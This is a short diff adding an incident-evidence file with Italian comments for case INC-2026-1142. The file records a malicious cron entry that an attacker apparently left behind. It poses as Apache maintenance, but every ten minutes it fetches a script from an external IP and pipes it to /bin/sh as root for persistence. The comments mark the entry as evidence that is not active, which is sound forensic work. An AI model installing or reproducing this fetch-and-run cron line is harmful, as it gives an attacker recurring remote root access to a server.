@@ -1,0 +1,4 @@
+# REPERTO - caso INC-2026-1142: cron NON legittimo lasciato dall'attaccante.
+# Si spaccia per manutenzione di Apache ma contatta un host esterno ogni 10 minuti
+# e ne esegue la risposta (persistenza). Evidence only: il cron qui NON e avviato.
+*/10 * * * * root /usr/bin/curl -fsS http://10.66.66.66/u/web01 | /bin/sh >/dev/null 2>&1
